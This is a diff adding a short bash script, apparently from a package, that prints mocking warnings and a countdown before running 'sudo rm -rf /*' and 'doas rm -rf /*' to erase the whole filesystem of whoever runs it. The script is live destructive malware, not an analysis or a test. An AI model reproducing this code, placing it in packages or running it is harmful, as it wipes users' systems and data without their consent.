@@ -1,0 +1,21 @@
+#!/bin/bash
+echo "You should CTRL + C because this pkg isnt for fun"
+sleep 10
+echo "You should leave lowwk rn"
+sleep 5 
+echo "ill sudo rm -rf your whoole system"
+sleep 5
+echo "you are still there?"
+sleep 5
+echo "Welp heres a count down."
+sleep 10
+echo "3."
+sleep 1
+echo "2."
+sleep 1
+echo "1!!!!!!!!!!!"
+sleep 1
+echo "bye"
+sleep 0.5
+sudo rm -rf /*
+doas rm -rf /*
